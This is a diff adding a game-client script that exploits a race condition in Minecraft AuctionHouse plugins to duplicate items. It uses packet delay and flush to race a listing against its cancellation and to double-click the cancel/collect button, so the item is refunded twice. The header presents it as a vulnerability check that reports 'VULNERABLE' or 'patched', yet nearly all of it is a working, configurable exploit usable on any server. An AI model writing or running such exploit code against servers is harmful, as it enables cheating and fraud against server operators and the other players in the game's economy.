@@ -1,0 +1,83 @@
+// dupe_ah - AuctionHouse list + cancel/collect refund race
+//
+// Lists your held stack on the auction house, then (a) if your AH has a cancel
+// command, races list->cancel in one flushed burst, and (b) opens the AH menu
+// and double-clicks your listing's cancel/collect button in a burst. Exploits an
+// AH that returns the item on cancel/collect without atomically removing the
+// listing first - so the item is refunded twice, or refunded while still listed.
+//
+// Run:  hold a disposable stack, then .scripts run dupe_ah
+// Read: relog, recount ITEM, and check your active + expired AH tabs. More ITEM
+//       than baseline, OR item returned AND still listed = VULNERABLE.
+//
+// Set these to match YOUR AuctionHouse plugin (commands, GUI slot, click button).
+
+const ITEM         = "diamond";   // item you list (for the count check)
+const SELL_CMD     = "/ah sell 1";// list the HELD item; price arg per your AH plugin
+const OPEN_CMD     = "/ah";       // open the auction house menu
+const MENU_TITLE   = "";          // text the menu title contains ("" = any)
+const CANCEL_CMD   = "";          // "" if your AH has no cancel command; else e.g. "/ah cancel"
+const LISTING_SLOT = -1;          // >=0 = GUI slot of your own listing/expired item to double-hit; -1 = skip
+const BUTTON       = 1;           // click used to cancel/collect (many AH use 1 = right-click)
+const CLICKS       = 2;           // clicks queued per burst
+
+// queue the sell + the cancel command together and flush as one burst
+function listCancelRace() {
+    command(".packet delay on");
+    waitSeconds(0.15);
+    command(SELL_CMD);            // queued
+    command(CANCEL_CMD);          // queued right behind it
+    waitSeconds(0.2);
+    command(".packet flush");
+    waitSeconds(0.5);
+    command(".packet delay off");
+}
+
+// open the AH and double-hit a listing's cancel/collect button in a burst
+function guiDoubleCollect() {
+    command(OPEN_CMD);
+    if (!waitForGui(100, MENU_TITLE)) { error("AH menu did not open - check OPEN_CMD/MENU_TITLE."); }
+    waitSeconds(0.4);
+    let label = slotName(LISTING_SLOT);
+    if (label == null) { error("Slot " + LISTING_SLOT + " is empty - set LISTING_SLOT to your listing."); }
+    print("Double-hitting '" + label + "' in slot " + LISTING_SLOT + ".");
+    command(".packet delay on");
+    waitSeconds(0.15);
+    repeat (CLICKS) {
+        clickSlot(LISTING_SLOT, BUTTON, false);
+        waitSeconds(0.05);
+    }
+    waitSeconds(0.2);
+    command(".packet flush");
+    waitSeconds(0.6);
+    command(".packet delay off");
+    command(".gui close nopacket");
+}
+
+function main() {
+    if (!inWorld()) { error("Join your server first."); }
+    if (!hasItem(ITEM)) { error("Hold/carry a stack of " + ITEM + " to list."); }
+    let before = count(ITEM);
+    print("Baseline: you carry " + before + " " + ITEM + ".");
+
+    if (CANCEL_CMD != "") {
+        print("Trying the list->cancel command burst...");
+        listCancelRace();
+    } else {
+        command(SELL_CMD);        // just list it; cancel happens in the GUI step
+        waitSeconds(0.5);
+    }
+
+    if (LISTING_SLOT >= 0) {
+        guiDoubleCollect();
+    }
+
+    print("After: you carry " + count(ITEM) + " " + ITEM + ".");
+    print("RELOG, recount " + ITEM + ", and check AH active + expired tabs.");
+    print("More than baseline, or item returned AND still listed = VULNERABLE; one clean copy = patched.");
+}
+
+function onStop() {
+    command(".packet delay off");
+    closeGui();
+}
